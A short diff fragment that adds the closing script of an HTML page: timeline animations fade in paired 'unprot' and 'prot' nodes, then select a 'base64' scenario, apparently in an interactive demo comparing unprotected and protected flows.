+        ease: 'power2.out'
+      });
+
+      tl.to(['#unprot-node-2', '#prot-node-2'], {
+        opacity: 1,
+        duration: 0.35,
+        ease: 'power2.out'
+      }, "+=0.25");
+
+      tl.to(['#unprot-node-3', '#prot-node-3'], {
+        opacity: 1,
+        duration: 0.35,
+        ease: 'power2.out'
+      }, "+=0.25");
+    }
+
+    selectScenario('base64');
+  </script>
+</body>
+</html>
